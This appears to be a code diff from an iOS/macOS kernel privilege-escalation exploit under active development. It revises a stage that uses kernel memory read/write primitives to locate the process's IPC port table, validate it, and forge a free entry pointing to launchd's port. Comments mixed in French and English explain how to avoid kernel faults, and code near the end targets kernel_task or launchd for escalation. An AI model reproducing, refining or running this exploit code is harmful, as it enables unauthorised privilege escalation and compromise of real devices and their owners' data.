@@ -1646,13 +1646,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v114: B1b — validate the port table against the KNOWN names from
-    // mach_port_space_info.  v113 proved the API works (kr=0, 1365 names) but
-    // returns no power-of-2 table size and no object addresses, so the size
-    // heuristic is dead.  New test: read the entry at three known names (two
-    // in use, one free) — the used ones must hold a live object with non-zero
-    // ie_bits, the free one must have ie_bits == 0.  The forge then targets the
-    // free entry (small index, safe offset) and restores it afterwards.
+    // v115: B1b — validate the table with ZERO-offset reads only.
+    // v114 died reading T + 515*16 where T was not a table (8 KiB past a 0x60-byte
+    // object = unmapped -> kernel fault).  New rule: never read past an object we
+    // have not validated.  mach_port_space_info tells us the smallest used name
+    // (0xff = 255), so indices 0..254 are free: a real port table therefore has
+    // its first 16 entries free (ie_bits == 0, ie_object = the free-list link).
+    // That check reads T[0:0x100] — offset zero, no risk.  Only then do we read
+    // the used entry at index 255 (guaranteed inside the table) for the ie_bits
+    // template, and forge on the free entry at index 1 (offset 16 bytes).
     BOOL escalated = NO;
     BOOL heapWriteOK = YES;
     uint64_t selfPort = 0, ipcSpace = 0, ipcTable = 0;
@@ -1670,7 +1672,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         krw_kreadbuf(myProcRo + 0x08, &taskAddr, sizeof(taskAddr));
         b1bOps++;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v114 task=%#llx procRo=%#llx ops=%d",
+            @"B1b_SYNC v115 task=%#llx procRo=%#llx ops=%d",
             taskAddr, myProcRo, b1bOps]];
         if (![self chainLooksLikeKernelPointer:taskAddr]) {
             [self writeRunLog:@"B1b ABORT bad task"];
@@ -1711,13 +1713,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             }
         }
 
-        // ===== S4: les noms connus de notre espace =====
-        uint32_t usedName[2] = {0, 0};
-        uint32_t usedType[2] = {0, 0};
-        int nUsed = 0;
-        uint32_t freeName = 0;
-        int nFree = 0;
-        uint32_t hostBitsTemplate = 0;
+        // ===== S4: le plus petit nom utilise (donc les index 0..N-1 sont libres) =====
+        uint32_t minUsedName = 0;
+        int haveMinUsed = 0;
         {
             ipc_info_space_t spaceInfo;
             ipc_info_name_array_t tblInfo = 0;
@@ -1740,41 +1738,32 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 uint32_t typ = te[e * esz + 2];
                 uint32_t urf = te[e * esz + 3];
                 uint32_t idx = nm & 0x00FFFFFF;
-                if (typ == 0 && urf == 0) {
-                    if (nFree == 0 || idx < (freeName & 0x00FFFFFF)) {
-                        freeName = nm;
-                        nFree = 1;
+                if (typ != 0 || urf != 0) {
+                    if (!haveMinUsed || idx < (minUsedName & 0x00FFFFFF)) {
+                        minUsedName = nm;
+                        haveMinUsed = 1;
                     }
-                } else if (nUsed < 2 && idx < 0x400) {
-                    usedName[nUsed] = nm;
-                    usedType[nUsed] = typ;
-                    nUsed++;
                 }
             }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S4_PICK nUsed=%d used0=%#010x(t=%#x) used1=%#010x(t=%#x) "
-                @"nFree=%d free=%#010x",
-                nUsed, usedName[0], usedType[0], usedName[1], usedType[1],
-                nFree, freeName]];
             vm_deallocate(mach_task_self(), (vm_address_t)tblInfo,
                 tblCnt * sizeof(ipc_info_name_t));
             if (treeInfo && treeCnt > 0)
                 vm_deallocate(mach_task_self(), (vm_address_t)treeInfo,
                     treeCnt * sizeof(ipc_info_tree_name_t));
-            if (nUsed < 2 || nFree == 0) {
-                [self writeRunLog:@"S4 ABORT pas assez de noms connus"];
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S4_MINUSED name=%#010x idx=%u have=%d",
+                minUsedName, minUsedName & 0x00FFFFFF, haveMinUsed]];
+            if (!haveMinUsed || (minUsedName & 0x00FFFFFF) < 16) {
+                [self writeRunLog:@"S4 ABORT pas de nom utilise exploitable"];
                 goto b1b_done;
             }
         }
-        // Le nom du host port sert de gabarit pour les ie_bits (type + SEND).
-        mach_port_name_t hostName = mach_host_self();
-        [self writeRunLog:[NSString stringWithFormat:
-            @"S4_HOST name=%#010x", hostName]];
 
-        // ===== S5: valider la table contre les noms connus =====
+        // ===== S5: valider la table par ses 16 premieres entrees (offset nul) =====
         uint64_t cands[5] = {cand50, cand40, cand60, cand30, cand68};
         const char *candNames[5] = {"port+0x50", "port+0x40", "port+0x60",
             "port+0x30", "port+0x68"};
+        uint32_t bitsTemplate = 0;
         for (int ci = 0; ci < 5 && !ipcTable; ci++) {
             uint64_t C = cands[ci];
             if (![self chainLooksLikeKernelPointer:C]) {
@@ -1812,67 +1801,70 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 if (![self chainLooksLikeKernelPointer:T] || T == C
                     || T == taskAddr || T == p) continue;
                 tblTried++;
-                // Les trois entrees de validation, a leur index reel.
-                uint64_t a0 = T + (uint64_t)(usedName[0] & 0x00FFFFFF) * 16;
-                uint64_t a1 = T + (uint64_t)(usedName[1] & 0x00FFFFFF) * 16;
-                uint64_t af = T + (uint64_t)(freeName & 0x00FFFFFF) * 16;
-                uint8_t b0[16], b1[16], bf[16];
-                memset(b0, 0, sizeof(b0));
-                memset(b1, 0, sizeof(b1));
-                memset(bf, 0, sizeof(bf));
-                if (krw_kreadbuf(a0, b0, sizeof(b0)) != KRWStatusOK) {
+                // (a) les 16 premieres entrees doivent etre libres — offset nul.
+                uint8_t tb[0x100];
+                memset(tb, 0, sizeof(tb));
+                if (krw_kreadbuf(T, tb, sizeof(tb)) != KRWStatusOK) {
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S5_EFAIL space+%#x=%#llx a0=%#llx", soff, T, a0]];
+                        @"S5_TBLFAIL space+%#x=%#llx", soff, T]];
                     b1bOps++;
                     continue;
                 }
                 b1bOps++;
-                if (krw_kreadbuf(a1, b1, sizeof(b1)) != KRWStatusOK) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S5_EFAIL space+%#x=%#llx a1=%#llx", soff, T, a1]];
-                    b1bOps++;
-                    continue;
-                }
-                b1bOps++;
-                if (krw_kreadbuf(af, bf, sizeof(bf)) != KRWStatusOK) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S5_EFAIL space+%#x=%#llx af=%#llx", soff, T, af]];
-                    b1bOps++;
-                    continue;
-                }
-                b1bOps++;
-                uint64_t o0, o1, of;
-                uint32_t t0, t1, tf, i0, i1, ifr;
-                memcpy(&o0, b0, 8); memcpy(&t0, b0 + 8, 4); memcpy(&i0, b0 + 12, 4);
-                memcpy(&o1, b1, 8); memcpy(&t1, b1 + 8, 4); memcpy(&i1, b1 + 12, 4);
-                memcpy(&of, bf, 8); memcpy(&tf, bf + 8, 4); memcpy(&ifr, bf + 12, 4);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S5_ENT space+%#x=%#llx used0(@%#llx obj=%#llx bits=%#010x idx=%#x) "
-                    @"used1(@%#llx obj=%#llx bits=%#010x idx=%#x) "
-                    @"free(@%#llx obj=%#llx bits=%#010x idx=%#x) ops=%d",
-                    soff, T, a0, o0, t0, i0, a1, o1, t1, i1, af, of, tf, ifr, b1bOps]];
-                BOOL usedOK = ([self chainLooksLikeKernelPointer:o0] && t0 != 0
-                    && [self chainLooksLikeKernelPointer:o1] && t1 != 0);
-                BOOL freeOK = (tf == 0);
-                if (usedOK && freeOK) {
-                    ipcSpace = C;
-                    ipcTable = T;
-                    freeIdx = (int)(freeName & 0x00FFFFFF);
-                    freeEntryAddr = af;
-                    hostBitsTemplate = t0;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S5_HIT space=%#llx (%s) table=%#llx (space+%#x) "
-                        @"freeEntry=%#llx freeName=%#010x bitsTemplate=%#010x",
-                        ipcSpace, candNames[ci], ipcTable, soff,
-                        freeEntryAddr, freeName, hostBitsTemplate]];
-                    break;
+                int allFree = 0;
+                for (int e = 0; e < 16; e++) {
+                    uint64_t eo; uint32_t eb, ei;
+                    memcpy(&eo, tb + e * 16, 8);
+                    memcpy(&eb, tb + e * 16 + 8, 4);
+                    memcpy(&ei, tb + e * 16 + 12, 4);
+                    BOOL ok = (eb == 0)
+                        && (eo == 0 || [self chainLooksLikeKernelPointer:eo]);
+                    if (ok) allFree++;
+                    if (e < 4)
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S5_E[%d] obj=%#llx bits=%#010x idx=%#x%@",
+                            e, eo, eb, ei, ok ? @" FREE" : @""]];
                 }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S5_REJECT usedOK=%d freeOK=%d", usedOK ? 1 : 0, freeOK ? 1 : 0]];
+                    @"S5_FREE space+%#x=%#llx allFree=%d/16", soff, T, allFree]];
+                if (allFree < 16) continue;
+                // (b) l'entree utilisee a l'index minUsedName — garantie dans la table.
+                uint64_t uAddr = T + (uint64_t)(minUsedName & 0x00FFFFFF) * 16;
+                uint8_t ub[16];
+                memset(ub, 0, sizeof(ub));
+                if (krw_kreadbuf(uAddr, ub, sizeof(ub)) != KRWStatusOK) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S5_UFAIL table=%#llx addr=%#llx", T, uAddr]];
+                    b1bOps++;
+                    continue;
+                }
+                b1bOps++;
+                uint64_t uObj; uint32_t uBits, uIdx;
+                memcpy(&uObj, ub, 8);
+                memcpy(&uBits, ub + 8, 4);
+                memcpy(&uIdx, ub + 12, 4);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_USED table=%#llx @%#llx obj=%#llx bits=%#010x idx=%#x ops=%d",
+                    T, uAddr, uObj, uBits, uIdx, b1bOps]];
+                if (![self chainLooksLikeKernelPointer:uObj] || uBits == 0) {
+                    [self writeRunLog:@"S5_REJECT entree utilisee invalide"];
+                    continue;
+                }
+                ipcSpace = C;
+                ipcTable = T;
+                bitsTemplate = uBits;
+                freeIdx = 1;
+                freeEntryAddr = T + 16;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S5_HIT space=%#llx (%s) table=%#llx (space+%#x) "
+                    @"bitsTemplate=%#010x forgeEntry=%#llx idx=1",
+                    ipcSpace, candNames[ci], ipcTable, soff,
+                    bitsTemplate, freeEntryAddr]];
+                break;
             }
         }
         if (!ipcTable) {
-            [self writeRunLog:@"S5 ABORT aucune table ne correspond aux noms connus"];
+            [self writeRunLog:@"S5 ABORT aucune table valide"];
             goto b1b_done;
         }
 
@@ -1897,7 +1889,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             }
         }
 
-        // ===== S7: FORGE sur l'entree libre, puis restauration =====
+        // ===== S7: FORGE sur l'entree libre d'index 1, puis restauration =====
         {
             BOOL canForge = (freeIdx >= 0
                 && [self chainLooksLikeKernelPointer:launchdPort]
@@ -1916,12 +1908,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 memcpy(&oldObj,  entBuf,      8);
                 memcpy(&oldBits, entBuf + 8,  4);
                 memcpy(&oldIdx,  entBuf + 12, 4);
-                // Gabarit : les bits d'une entree en usage, generation remise a 0
-                // (le nom libre a une generation nulle).
-                uint32_t forgeBits = (hostBitsTemplate & 0x00FFFFFF) | 0x00000001;
+                uint32_t forgeBits = (bitsTemplate & 0x00FFFFFF) | 0x00000001;
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S7_PRE obj=%#llx bits=%#010x idx=%#x -> bits=%#010x (tpl=%#010x)",
-                    oldObj, oldBits, oldIdx, forgeBits, hostBitsTemplate]];
+                    oldObj, oldBits, oldIdx, forgeBits, bitsTemplate]];
 
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S7_W1 entry+0 @ %#llx <- %#llx", freeEntryAddr, launchdPort]];
@@ -1953,7 +1943,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     (rbBits == forgeBits) ? 1 : 0, b1bOps]];
 
                 if (rbObj == launchdPort && rbBits == forgeBits) {
-                    mach_port_name_t forgeName = (mach_port_name_t)freeName;
+                    mach_port_name_t forgeName = (mach_port_name_t)freeIdx;
                     [self writeRunLog:[NSString stringWithFormat:
                         @"S7_NAME name=%#010x idx=%d", forgeName, freeIdx]];
                     int ltPid = -1;
@@ -1976,7 +1966,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         (kr == KERN_SUCCESS && ltPid == 1) ? @"CONFIRMED" : @"UNVERIFIED"]];
                 }
 
-                // Restauration de l'entree libre (liste des entrees libres).
                 uint64_t restoreBits = ((uint64_t)oldIdx << 32) | (uint64_t)oldBits;
                 int r1 = krw_kwrite64_f2b(freeEntryAddr, oldObj);
                 int r2 = krw_kwrite64_f2b(freeEntryAddr + 8, restoreBits);
@@ -1995,7 +1984,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v114: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v115: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
